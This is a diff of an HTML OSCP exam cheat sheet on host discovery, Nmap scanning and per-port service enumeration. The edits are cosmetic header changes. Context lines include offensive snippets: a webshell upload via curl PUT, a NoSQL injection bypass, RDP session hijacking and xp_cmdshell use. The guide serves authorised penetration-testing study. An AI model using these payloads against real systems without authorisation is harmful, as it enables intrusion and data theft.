@@ -1,6 +1,6 @@
 <blockquote><p><strong>PRE-EXAM ONLY — external links:</strong> the few external links in this file (tmux install sources) are pre-exam research/setup only. Do not fetch or install anything during the exam; everything exam-day is offline in this app.</p></blockquote>
 <details id="ref-0-table-of-contents" open>
-<summary>📋 Contents — Enumeration</summary>
+<summary>Contents — Enumeration</summary>
 <p><a href="#ref-0-v5-navigation-note">0. Start here — one machine at a time</a> · <a href="#ref-1-pre-engagement-setup">1. Pre-engagement setup</a> (tmux config lives in <a href="#ref-appendix-a-tmux">Appendix A</a>) · <a href="#ref-2-reconnaissance-host-discovery">2. Host discovery</a> · <a href="#ref-3-nmap-port-scanning">3. Nmap &amp; port scanning</a> · <a href="#ref-4-service-enumeration-every-port">4. Service enumeration — every port</a> · <a href="#ref-5-vulnerability-identification">5. Vulnerability identification</a> · <a href="#ref-appendix-a-tmux">Appendix A — tmux setup &amp; operator runbook</a></p>
 </details>
 <h2 id="ref-0-v5-navigation-note">0. START HERE — one machine at a time</h2>
@@ -29,9 +29,9 @@ test -n "$IP" &amp;&amp; mkdir -p scans/nmap &amp;&amp; sudo nmap -Pn -n -p- --o
 <p><strong>Session switching:</strong> <kbd>Ctrl+A</kbd>, then <kbd>s</kbd> (tmux session picker). Re-running <code>target.sh</code> for an existing session <em>reattaches</em> without replacing its variables. <code>tmux set-environment</code> affects <em>future</em> processes, not open shells; avoid changing target IPs in place.</p>
 <div class="quickLinks"><a href="#ref-1-3-tmux-setup-never-work-without-it">Pre-exam: install scripts</a><a href="#ref-exam-tmux-operator-runbook">During exam: tmux + logs</a><a href="#ref-3-1-nmap-workflow-fast-default-adaptive-rate">Nmap workflow</a><a href="#ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">HTTP / Nikto</a></div>
 </div>
-<h2 id="ref-1-pre-engagement-setup">1. PRE-ENGAGEMENT SETUP</h2>
+<h2 id="ref-1-pre-engagement-setup">1. Pre-engagement Setup</h2>
 <details id="ref-1-1-environment-variables">
-<summary>⚙️ 1.1 Target variables — no global IP</summary>
+<summary>1.1 Target variables — no global IP</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when setting up each target session before running commands that rely on $IP, $TARGET, $DOMAIN, $DC, $LHOST, or $LPORT.</p><p><b>Expected output:</b> Look for paths printed by command -v for tmux, nmap, awk, and sed, a tmux version supporting new-session -e, and a tun0 IPv4 address after connecting the exam VPN.</p><p><b>If it fails:</b> If it fails because tun0 has no address, reconnect the exam VPN and re-check; never fix it by exporting a global IP into ~/.bashrc or a shared terminal.</p></div>
 <p><b>Multiple OSCP machines:</b> do <b>not</b> put <code>export IP=10.10.10.x</code> into <code>~/.bashrc</code>, <code>~/.zshrc</code> or a shared terminal. Every machine must have its own IP, evidence and scan path. The <a href="#ref-1-3-tmux-setup-never-work-without-it">tmux target.sh setup</a> defines environment variables separately per session; the <a href="#ref-exam-tmux-operator-runbook">During Exam runbook</a> shows launching several sessions.</p>
 <pre class="ref-code"><code class="language-bash"># Verify BEFORE exam day: commands and display interfaces
@@ -42,7 +42,7 @@ ip -4 -o addr show dev tun0  # run again after connecting the exam VPN
 <p><b>During the exam:</b> <code>IP</code> = that machine only; <code>TARGET</code> = machine label; <code>DOMAIN</code> and <code>DC</code> are optional AD context; <code>LHOST</code> is captured from <code>tun0</code> at session creation; <code>LPORT</code> is optional and should be different when running simultaneous listeners.</p>
 </details>
 <details id="ref-1-2-directory-structure">
-<summary>📁 1.2 Per-machine directory layout (no shared scan output)</summary>
+<summary>1.2 Per-machine directory layout (no shared scan output)</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when launching a new target, so each machine gets its own ~/oscp/&lt;target&gt;/ folder with separate loot, exploits, and scan files.</p><p><b>Needs:</b> ~/bin/target.sh installed and the correct target IP or label, with scans/nmap created later by the section 3.1 Nmap workflow inside that session.</p><p><b>If it fails:</b> If it fails and pwd shows another machine&#x27;s folder, switch to the correct tmux session before scanning; never write machine B results into machine A&#x27;s directory.</p></div>
 <p><code>~/bin/target.sh</code> creates a separate folder under <code>~/oscp/</code> for each host. Do not manually run one shared <code>newbox</code> or keep changing a global <code>$IP</code>.</p>
 <pre class="ref-code"><code class="language-text">~/oscp/
@@ -61,7 +61,7 @@ ip -4 -o addr show dev tun0  # run again after connecting the exam VPN
 </details>
 <p><strong>1.3 tmux setup — moved to <a href="#ref-appendix-a-tmux">Appendix A (tmux setup &amp; operator runbook)</a> at the end of this file.</strong> Install and test <em>before exam day</em> (<code>bash tmux/install.sh</code>, then <code>bash tmux/install.sh --check</code>); do not install or rewrite tmux config during the exam. The full Night Ops theme, clipboard setup, script sources and troubleshooting live in the appendix — nothing was deleted.</p>
 <details id="ref-1-4-wordlists-every-important-path">
-<summary>📚 1.4 Wordlists --- Every Important Path</summary>
+<summary>1.4 Wordlists — Every Important Path</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when picking a list for password cracking, web content discovery, DNS subdomains, usernames, SNMP communities, or a justified default-credential check.</p><p><b>Needs:</b> SecLists installed under /usr/share/seclists and rockyou.txt decompressed first if only rockyou.txt.gz is present.</p><p><b>Expected output:</b> Look for the exact list matching the job, such as raft-medium-directories.txt for web paths or subdomains-top1million-5000.txt for DNS, and confirm the path exists before launching the tool.</p><p><b>If it fails:</b> If it fails because a path is missing, check for the .gz form or a missing SecLists package and fix it before exam day rather than substituting an unrelated list mid-scan.</p></div>
 <pre class="ref-code"><code class="language-bash"># Passwords
 /usr/share/wordlists/rockyou.txt   # may be rockyou.txt.gz — decompress first: sudo gzip -dk /usr/share/wordlists/rockyou.txt.gz
@@ -91,7 +91,7 @@ ip -4 -o addr show dev tun0  # run again after connecting the exam VPN
 </code></pre>
 </details>
 <details id="ref-1-5-tool-verification-confirm-these-are-installed">
-<summary>🛠️ 1.5 Tool Verification --- Confirm These Are Installed</summary>
+<summary>1.5 Tool Verification — Confirm These Are Installed</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this before exam day, and after any Kali update, to confirm core tools such as nmap, ffuf, nxc, evil-winrm, BloodHound collectors, and certipy are present.</p><p><b>Needs:</b> Kali packages for the core tools; optional tools such as bloodyAD are not stock Kali and their absence is not exam-blocking.</p><p><b>Expected output:</b> Look for a path printed for every core command -v line, plus version or help text from nxc, certipy, impacket-psexec, and the BloodHound collectors.</p><p><b>If it fails:</b> If it fails for a core tool, install the Kali package before the exam and re-verify; do not chase surprise pip upgrades immediately before the exam.</p></div>
 <pre class="ref-code"><code class="language-bash"># Core commands — verify BEFORE exam day:
 command -v nmap autorecon gobuster feroxbuster ffuf nikto whatweb wpscan
@@ -124,7 +124,7 @@ rusthound-ce -h 2&gt;/dev/null | head
 </code></pre>
 </details>
 <details id="ref-1-6-pre-exam-checklist">
-<summary>🔥 1.6 Pre-Exam Checklist</summary>
+<summary>1.6 Pre-Exam Checklist</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this once the exam clock starts and before your first scan, to confirm VPN, tun0, Burp, tmux logging, notes, screenshots, and the control panel are ready.</p><p><b>Needs:</b> the exam VPN only with other VPNs disconnected, the first target IP from the control panel, /etc/hosts ready to edit, and known-good nc and msfvenom tests.</p><p><b>Expected output:</b> Look for every box ticked, tun0 up in ip a, a ping reply from the first target inside its own session, and tmux log files containing real content, not just filenames.</p><p><b>If it fails:</b> If it fails on VPN or tun0, fix the connection and disconnect any other VPN before scanning; do not start enumeration against a target you cannot reliably reach.</p></div>
 <pre class="ref-code"><code>[ ] VPN connected — verify with: ping -c1 &lt;first-target-IP-from-the-control-panel&gt; (from inside that target's session — $IP is empty outside it)
 [ ] tun0 interface up — ip a show tun0
@@ -144,9 +144,9 @@ rusthound-ce -h 2&gt;/dev/null | head
 <hr/>
 <hr/>
 <p><strong>During-exam tmux operator runbook — moved to <a href="#ref-appendix-a-tmux">Appendix A (tmux setup &amp; operator runbook)</a> at the end of this file.</strong> Use the already-tested <code>target.sh</code> and tmux bindings; do not reinstall tmux/plugins or rewrite scripts during the exam. Nothing was deleted.</p>
-<h2 id="ref-2-reconnaissance-host-discovery">2. RECONNAISSANCE &amp; HOST DISCOVERY</h2>
+<h2 id="ref-2-reconnaissance-host-discovery">2. Reconnaissance &amp; Host Discovery</h2>
 <details id="ref-2-1-network-sweep-find-live-hosts">
-<summary>🌐 2.1 Network Sweep --- Find Live Hosts</summary>
+<summary>2.1 Network Sweep — Find Live Hosts</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this at the start, once the control panel gives the scope, to find live hosts before per-host port scans.</p><p><b>Needs:</b> the exact in-scope CIDR from the Exam Control Panel set as SCOPE_CIDR, the exam VPN up, and a scans/nmap directory for the saved hosts file.</p><p><b>If it fails:</b> If it fails and finds no hosts, re-check the CIDR and VPN and cross-check with fping; do not use netdiscover or arp-scan, since ARP does not cross the tun0 tunnel.</p></div>
 <pre class="ref-code"><code class="language-bash"># Define the scope once, from the Exam Control Panel (exact in-scope CIDR only):
 SCOPE_CIDR=10.10.10.0/24   # replace with your exam range — never sweep a hardcoded example range
@@ -169,7 +169,7 @@ grep -o 'portid="[0-9]*"' scans/nmap/masscan.xml | grep -o '[0-9]*' | sort -un |
 </code></pre>
 </details>
 <details id="ref-2-2-etc-hosts-management">
-<summary>📝 2.2 /etc/hosts Management</summary>
+<summary>2.2 /etc/hosts Management</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when a hostname or virtual host is discovered from a certificate, banner, or DNS, so name-based web apps route to the right target.</p><p><b>Needs:</b> the target $IP, the real $DOMAIN from the cert or banner rather than a guessed domain.local, sudo for /etc/hosts, and a SecLists subdomain list for vhost fuzzing.</p><p><b>Expected output:</b> Look for the IP and hostnames present once in /etc/hosts, a Host-header curl response that differs from the bare-IP response, and gobuster or ffuf vhost hits that stand out from the baseline.</p><p><b>If it fails:</b> If it fails and every vhost looks identical, check for a wrong or duplicate /etc/hosts line and re-measure the default response size before trusting ffuf filtering.</p></div>
 <pre class="ref-code"><code class="language-bash"># Add target to hosts
 grep -q "$IP" /etc/hosts || echo "$IP domain.local dc01.domain.local" | sudo tee -a /etc/hosts   # /etc/hosts needs root; the guard stops duplicate lines on re-runs
@@ -184,9 +184,9 @@ ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u htt
 </code></pre>
 </details>
 <hr/>
-<h2 id="ref-3-nmap-port-scanning">3. NMAP &amp; PORT SCANNING</h2>
+<h2 id="ref-3-nmap-port-scanning">3. Nmap &amp; Port Scanning</h2>
 <details id="ref-3-1-nmap-workflow-fast-default-adaptive-rate">
-<summary>🔍 3.1 Nmap Workflow — Reliable Two-Pass Baseline</summary>
+<summary>3.1 Nmap Workflow — Reliable Two-Pass Baseline</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this as the first enumeration pass on every host: clean full-TCP discovery, then -sC -sV fingerprinting of confirmed open ports, then targeted UDP.</p><p><b>If it fails:</b> If it fails with a sparse or inconsistent port map, stop noisy tools against that host, prove the VPN or pivot route and one known service, then repeat discovery at calmer -T3 timing.</p></div>
 <p><code>[SCAN:RELIABLE] [OUTPUT:TRIAGE]</code></p>
 <blockquote>
@@ -262,7 +262,7 @@ Still inconsistent? record it as a network/pivot problem, not "no service"
 <p>This is a reliability tactic, not a claim that one timing profile is universally best. Your current VPN/pivot and observed packet loss decide the rate.</p>
 </details>
 <details id="ref-3-2-nmap-tips-tricks">
-<summary>⚡ 3.2 Nmap Tips &amp; Tricks</summary>
+<summary>3.2 Nmap Tips &amp; Tricks</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this after the section 3.1 baseline when a firewall, a host that looks down, a proxychains pivot, or XML parsing needs a different Nmap approach.</p><p><b>Needs:</b> the $ports list from section 3.1, root for SYN and ACK scans, and a working proxychains configuration before scanning through a pivot with -sT.</p><p><b>If it fails:</b> If it fails with incomplete results, remove the --min-rate floor and retry calmer, add -Pn if the host is known up, and skip NULL and FIN scans on Windows targets.</p></div>
 <pre class="ref-code"><code class="language-bash"># Optional acceleration AFTER a stable discovery baseline
 --min-rate 1000 --max-retries 2
@@ -300,7 +300,7 @@ for port in tree.findall('.//port[@protocol=\"tcp\"]'):
 </code></pre>
 </details>
 <details id="ref-3-3-autorecon-background-assistant-manual-enumeration-still-primary">
-<summary>🚀 3.3 AutoRecon — Background Assistant, Manual Enumeration Still Primary</summary>
+<summary>3.3 AutoRecon — Background Assistant, Manual Enumeration Still Primary</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this on a low-priority host instead of the manual full-TCP pass, or after it, while you manually enumerate the highest-signal services yourself.</p><p><b>Needs:</b> sudo, the target $IP, and acceptance that AutoRecon duplicates the section 3.1 scans and writes its own results/&lt;IP&gt;/ tree.</p><p><b>If it fails:</b> If it fails or disagrees with your manual scan, trust scans/nmap/tcp-all.nmap from section 3.1 and continue manual enumeration rather than waiting on AutoRecon.</p></div>
 <pre class="ref-code"><code class="language-bash"># Basic
 # TRADE-OFF: AutoRecon runs its own full-TCP + top-UDP + per-service scans — it DUPLICATES
@@ -332,9 +332,9 @@ sudo autorecon $IP --single-target --output ~/oscp/$IP/   # AutoRecon creates re
 </code></pre>
 </details>
 <hr/>
-<h2 id="ref-4-service-enumeration-every-port">4. SERVICE ENUMERATION --- EVERY PORT</h2>
+<h2 id="ref-4-service-enumeration-every-port">4. Service Enumeration — Every Port</h2>
 <details id="ref-4-1-ftp-port-21">
-<summary>📁 4.1 FTP --- Port 21</summary>
+<summary>4.1 FTP — Port 21</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 21 is open, to fingerprint the FTP server, test anonymous login, and check for readable configs, backups, or SSH keys.</p><p><b>Needs:</b> the banner version noted for searchsploit, anonymous or known credentials, a loot/ftp folder, and binary mode set before any file transfer.</p><p><b>Expected output:</b> Look for a version banner, a successful anonymous or credentialed login, a directory listing including hidden files, and ftp-anon or ftp-syst script results confirming access.</p></div>
 <p><code>[PORT:21] [SERVICE:FTP]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
@@ -417,7 +417,7 @@ SITE CPTO /var/www/html/passwd.txt
 </code></pre>
 </details>
 <details id="ref-4-2-ssh-port-22">
-<summary>🔐 4.2 SSH --- Port 22</summary>
+<summary>4.2 SSH — Port 22</summary>
 <div class="refFormatNotes"><p><b>Needs:</b> the server banner or nmap -sV version, a valid username with password or private key set to chmod 600, and a lockout check plus small shortlist before any guessing.</p><p><b>Expected output:</b> Look for the OpenSSH version in the banner, the offered algorithms from ssh2-enum-algos, and an accepted key or password landing you at a shell prompt.</p></div>
 <p><code>[PORT:22] [SERVICE:SSH]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
@@ -502,7 +502,7 @@ nmap -sV -p22 "$TARGET"
 <p>Primary: <a data-pre-exam-only href="https://www.qualys.com/regresshion-cve-2024-6387" target="_blank" rel="noopener noreferrer">https://www.qualys.com/regresshion-cve-2024-6387 ↗</a></p>
 </details>
 <details id="ref-4-3-smtp-port-25-465-587">
-<summary>📧 4.3 SMTP --- Port 25 / 465 / 587</summary>
+<summary>4.3 SMTP — Port 25 / 465 / 587</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when SMTP is open, mainly plain port 25, to fingerprint the server and enumerate valid recipients; check TLS and auth expectations before treating 465 or 587 the same way.</p><p><b>Needs:</b> a real $DOMAIN for full RCPT addresses, a username list such as SecLists names.txt, and swaks for the stop-at-RCPT relay capability check.</p><p><b>Expected output:</b> Look for the banner and EHLO capabilities, smtp-commands results, and RCPT responses that differ between likely-valid and invalid recipients; a 252 or 502 from VRFY proves nothing.</p><p><b>If it fails:</b> If it fails because VRFY and EXPN are disabled, switch to RCPT TO with full addresses, and if every recipient is accepted, treat it as catch-all behaviour rather than proof each user exists.</p></div>
 <p><code>[PORT:25] [PORT:465] [PORT:587] [SERVICE:SMTP]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
@@ -533,7 +533,7 @@ nmap --script smtp-open-relay $IP -p25
 </code></pre>
 </details>
 <details id="ref-4-4-dns-port-53">
-<summary>🌐 4.4 DNS --- Port 53</summary>
+<summary>4.4 DNS — Port 53</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 53 is open and a domain is known, to query records, always try a zone transfer, and brute-force subdomains.</p><p><b>Needs:</b> the real $DOMAIN from a cert or banner, the DNS server $IP, and a SecLists subdomain list for dnsrecon, gobuster, fierce, or amass.</p><p><b>Expected output:</b> Look for A, MX, TXT, NS, and SOA answers, a full AXFR record dump if transfer is allowed, and discovered hostnames to add to /etc/hosts before re-running web enumeration.</p><p><b>If it fails:</b> If it fails with AXFR REFUSED, that is the normal hardened answer, so move to subdomain brute force; a refused ANY query likewise proves nothing.</p></div>
 <p><code>[PORT:53] [SERVICE:DNS]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── BASIC QUERIES ──
@@ -571,7 +571,7 @@ dig @$IP $DOMAIN DS
 </code></pre>
 </details>
 <details id="ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">
-<summary>🌍 4.5 HTTP / HTTPS --- Ports 80, 443, 8080, 8443, 8000, 8888</summary>
+<summary>4.5 HTTP / HTTPS — Ports 80, 443, 8080, 8443, 8000, 8888</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this for each confirmed HTTP or HTTPS service, with the real scheme, port, and virtual host set as WEB_URL, before content discovery and manual checks.</p><p><b>If it fails:</b> If it fails with every path returning the same size or a 200 custom error page, re-measure the 404 baseline and switch ffuf filtering to word or line counts, and manually validate Nikto findings.</p></div>
 <p><code>[WEB:ENUM] [PORT:80] [PORT:443] [VHOST]</code></p>
 <p><strong>Run Nikto after confirming each HTTP/HTTPS service.</strong> Do this for the actual scheme, port, and virtual host (not blindly against every open port). It is a noisy scanner; validate every finding manually. Use separate scan files per target/port.</p>
@@ -759,7 +759,7 @@ curl -X PUT "$WEB_URL/shell.php" -d "&lt;?php system(\$_GET['cmd']); ?&gt;"
 </code></pre>
 </details>
 <details id="ref-4-6-smb-ports-139-445">
-<summary>🖥️ 4.6 SMB --- Ports 139, 445</summary>
+<summary>4.6 SMB — Ports 139, 445</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when 139 or 445 is open, to fingerprint the host, test null and guest sessions, list shares, and enumerate users, groups, and sessions.</p><p><b>Needs:</b> null, guest, or authenticated credentials, a scans/smb directory for enum4linux-ng output, and care that smbclient -p means port, not password.</p></div>
 <p><code>[PORT:445] [PORT:139] [SERVICE:SMB]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
@@ -837,7 +837,7 @@ gpp-decrypt "ENCRYPTEDPASSWORD"
 </code></pre>
 </details>
 <details id="ref-4-7-ldap-ports-389-636-3268-3269">
-<summary>📒 4.7 LDAP --- Ports 389, 636, 3268, 3269</summary>
+<summary>4.7 LDAP — Ports 389, 636, 3268, 3269</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when LDAP, LDAPS, or Global Catalog ports are open on a domain controller, to dump users, computers, groups, SPNs, and descriptions.</p><p><b>Needs:</b> the base DN derived from $DOMAIN or namingContexts, anonymous bind or valid credentials in user@domain form, and a scans/ldap directory for the dump.</p><p><b>Expected output:</b> Look for namingContexts in the root DSE, sAMAccountName lists, adminCount=1 users, servicePrincipalName entries, no-preauth accounts, and passwords hiding in description fields.</p><p><b>If it fails:</b> If it fails with anonymous bind denied or no such object, verify the base DN, retry authenticated with the AD bind format, and try the Global Catalog on 3268.</p></div>
 <p><code>[AD:LDAP] [PORT:389] [PORT:636]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── ANONYMOUS BIND ──
@@ -884,7 +884,7 @@ ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" | grep -i pass
 </code></pre>
 </details>
 <details id="ref-4-8-nfs-port-2049">
-<summary>📂 4.8 NFS --- Port 2049</summary>
+<summary>4.8 NFS — Port 2049</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 2049 or rpcinfo shows NFS, to list exports, mount one, and check for no_root_squash or UID-based file access.</p><p><b>Needs:</b> the exact export path from showmount -e, sudo to mount under /mnt/nfs, and a shell on the target before reading its /etc/exports or running a planted SUID binary.</p><p><b>If it fails:</b> If it fails to mount, check the export ACL and try the NFSv4 mount form; if files are unreadable due to UID ownership, create a matching-UID user on Kali instead of forcing permissions.</p></div>
 <p><code>[LINUX:NFS] [PORT:2049]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── ENUMERATION ──
@@ -927,7 +927,7 @@ cat /mnt/nfs/sensitive_file
 </code></pre>
 </details>
 <details id="ref-4-9-rpc-ports-111-135">
-<summary>🔌 4.9 RPC --- Ports 111, 135</summary>
+<summary>4.9 RPC — Ports 111, 135</summary>
 <div class="refFormatNotes"><p><b>Needs:</b> a null session or valid credentials for rpcclient with the host last, remembering rpcclient -p is port not password, plus the domain SID from querydominfo for lookupsids.</p></div>
 <p><code>[PORT:111] [PORT:135] [SERVICE:RPC]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── RPCBIND (111) ──
@@ -973,7 +973,7 @@ impacket-rpcdump $IP | grep -i print
 </code></pre>
 </details>
 <details id="ref-4-10-snmp-port-161-udp">
-<summary>📡 4.10 SNMP --- Port 161 UDP</summary>
+<summary>4.10 SNMP — Port 161 UDP</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when UDP 161 is open or open|filtered, to brute-force the community string and walk process, software, interface, port, and user data.</p><p><b>Needs:</b> UDP reachability to port 161, the correct SNMP version and community for v1 or v2c, a writable community only for snmpset, SNMPv3 user and auth or priv keys for v3, and a scans/snmp directory.</p><p><b>If it fails:</b> If it fails with timeouts and no response, re-check the community string and v1 versus v2c version, try onesixtyone or snmp-brute with the SecLists community list, and use snmpwalk on 1.3.6.1.2.1.1 if snmp-check is not installed.</p></div>
 <p><code>[PORT:161] [SERVICE:SNMP]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── COMMUNITY STRING BRUTEFORCE ──
@@ -1024,7 +1024,7 @@ snmpwalk -v3 -l authPriv -u $SNMP_USER -a SHA -A $SNMP_AUTH -x AES -X $SNMP_PRIV
 </code></pre>
 </details>
 <details id="ref-4-11-mysql-port-3306">
-<summary>🗄️ 4.11 MySQL --- Port 3306</summary>
+<summary>4.11 MySQL — Port 3306</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 3306 is open, to log in, enumerate databases and users, and test LOAD_FILE, OUTFILE webshell, and UDF paths.</p><p><b>Needs:</b> valid MySQL credentials, and for file write the FILE privilege, secure_file_priv empty, and a writable web path; for UDF a staged raptor_udf2.so and a writable plugin_dir.</p><p><b>Expected output:</b> Look for database and table lists, user rows with authentication_string hashes, @@version and secure_file_priv values, and LOAD_FILE returning file contents rather than NULL.</p><p><b>If it fails:</b> If it fails with access denied or LOAD_FILE returning NULL, check the exact credentials, SHOW GRANTS, secure_file_priv, and whether the file path exists and is readable by the MySQL server user.</p></div>
 <p><code>[PORT:3306] [SERVICE:MYSQL]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── CONNECT ──
@@ -1076,7 +1076,7 @@ nmap --script mysql-info,mysql-databases,mysql-users,mysql-empty-password -p3306
 </code></pre>
 </details>
 <details id="ref-4-12-mssql-port-1433">
-<summary>🗄️ 4.12 MSSQL --- Port 1433</summary>
+<summary>4.12 MSSQL — Port 1433</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 1433 is open, to enumerate databases, permissions, and linked servers, and to test xp_cmdshell or OLE automation for command execution.</p><p><b>Needs:</b> a SQL or Windows-auth login via impacket-mssqlclient, sysadmin rights to enable xp_cmdshell, your real $LHOST in any download URL, and a real linked-server name from sysservers.</p><p><b>If it fails:</b> If it fails to enable xp_cmdshell, check fn_my_permissions for sysadmin, verify domain versus local-auth login format, and try the linked-server path before assuming the service is unusable.</p></div>
 <p><code>[PORT:1433] [SERVICE:MSSQL]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── CONNECT ──
@@ -1125,7 +1125,7 @@ nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth -q "EXEC xp_cmdshell 
 </code></pre>
 </details>
 <details id="ref-4-13-rdp-port-3389">
-<summary>🖥️ 4.13 RDP --- Port 3389</summary>
+<summary>4.13 RDP — Port 3389</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 3389 is open and you have credentials or an NTLM hash, to fingerprint encryption and open a desktop session with xfreerdp.</p><p><b>Expected output:</b> Look for rdp-enum-encryption results and an authenticated desktop session, with clipboard or drive redirection working if you enabled those flags.</p></div>
 <p><code>[PORT:3389] [SERVICE:RDP]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
@@ -1179,7 +1179,7 @@ tscon &lt;ID&gt; /dest:console   # Hijack another user's session — use the rea
 </code></pre>
 </details>
 <details id="ref-4-14-winrm-ports-5985-5986">
-<summary>🔧 4.14 WinRM --- Ports 5985, 5986</summary>
+<summary>4.14 WinRM — Ports 5985, 5986</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when 5985 or 5986 is open and you have credentials or an NTLM hash, to get a PowerShell session with evil-winrm.</p><p><b>Needs:</b> an account authorized for WinRM, typically local admin or Remote Management Users, the correct port with -S for SSL on 5986, and local folders ready if using -e or -s.</p><p><b>Expected output:</b> Look for nxc winrm accepting the credentials and evil-winrm landing at a PowerShell prompt where whoami confirms the expected user.</p><p><b>If it fails:</b> If it fails despite SMB working, check 5985 versus 5986 with the -S flag, domain format, and WinRM group authorization; SMB authentication alone does not prove WinRM access.</p></div>
 <p><code>[PORT:5985] [PORT:5986] [SERVICE:WINRM]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── CHECK IF ACCESSIBLE ──
@@ -1208,7 +1208,7 @@ evil-winrm -i $IP -c cert.pem -k key.pem -S
 </code></pre>
 </details>
 <details id="ref-4-15-redis-port-6379">
-<summary>! 4.15 Redis --- Port 6379</summary>
+<summary>4.15 Redis — Port 6379</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 6379 is open, to test unauthenticated access, read keys and config, and check webshell, SSH-key, or cron write paths.</p><p><b>Needs:</b> unauthenticated access or the AUTH password entered inside redis-cli, CONFIG permission, a writable target directory, and the original dir and dbfilename recorded before any save.</p><p><b>Expected output:</b> Look for PONG from ping, version and OS from info server, config values from config get, and keys listed with SCAN rather than KEYS.</p><p><b>If it fails:</b> If it fails with NOAUTH, authenticate inside the shell first; if save or config set is refused, check protected mode, config permissions, and directory writability, and restore the recorded dir and dbfilename.</p></div>
 <p><code>[PORT:6379] [SERVICE:REDIS]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── UNAUTHENTICATED ACCESS ──
@@ -1266,7 +1266,7 @@ test -s "$SHORTLIST" &amp;&amp; hydra -P "$SHORTLIST" redis://$IP -t 1 -f
 </code></pre>
 </details>
 <details id="ref-4-16-oracle-tns-port-1521">
-<summary>🔶 4.16 Oracle TNS --- Port 1521</summary>
+<summary>4.16 Oracle TNS — Port 1521</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 1521 is open, to get the listener version, discover the SID or service name, and only then attempt an authenticated SQL or ODAT path.</p><p><b>If it fails:</b> If it fails with ORA-12505, the SID or service name is wrong, so rediscover it with odat sidguesser; if sqlplus is missing, use the odat-only path and do not run odat all by default.</p></div>
 <p><code>[PORT:1521] [SERVICE:ORACLE]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── LISTENER / VERSION FIRST ──
@@ -1297,7 +1297,7 @@ odat --help
 </code></pre>
 </details>
 <details id="ref-4-17-mongodb-port-27017">
-<summary>🍃 4.17 MongoDB --- Port 27017</summary>
+<summary>4.17 MongoDB — Port 27017</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when port 27017 is open, or a web form suggests a MongoDB backend, to enumerate databases and collections or test NoSQL injection payloads.</p><p><b>Needs:</b> mongosh rather than the removed legacy mongo shell, credentials if authentication is enabled, and real database and collection names from show dbs and show collections.</p><p><b>Expected output:</b> Look for database lists, user records from db.getUsers, connectionStatus details, collection names, and documents returned by find().pretty().</p><p><b>If it fails:</b> If it fails with an authentication error, connect with the discovered credentials to the admin database; if injection payloads do nothing, check whether the app expects form fields or a JSON body.</p></div>
 <p><code>[PORT:27017] [SERVICE:MONGODB]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── CONNECT ──
@@ -1324,7 +1324,7 @@ username=admin'%20||%20'1'=='1'&amp;password=x
 </code></pre>
 </details>
 <details id="ref-4-18-vnc-ports-5900-5909">
-<summary>🖥️ 4.18 VNC --- Ports 5900-5909</summary>
+<summary>4.18 VNC — Ports 5900-5909</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when ports 5900-5909 are open, to fingerprint the VNC server, connect to the right display, or decrypt a saved VNC password.</p><p><b>Needs:</b> the correct display or explicit port such as ::5901, a VNC password or saved hex value, and a small shortlist plus lockout check before any guessing.</p><p><b>Expected output:</b> Look for vnc-info security types and version from nmap, then a desktop session in vncviewer once the password is accepted.</p><p><b>If it fails:</b> If it fails to connect, verify the display offset and explicit port, check which security types the server offers, and remember a saved password hex longer than 16 chars is truncated to the first 8 bytes.</p></div>
 <p><code>[PORT:5900] [SERVICE:VNC]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
@@ -1354,7 +1354,7 @@ print(DES3.new(key, DES3.MODE_ECB).decrypt(enc).rstrip(b'\x00'))"
 </code></pre>
 </details>
 <details id="ref-4-19-other-notable-services">
-<summary>📞 4.19 Other Notable Services</summary>
+<summary>4.19 Other Notable Services</summary>
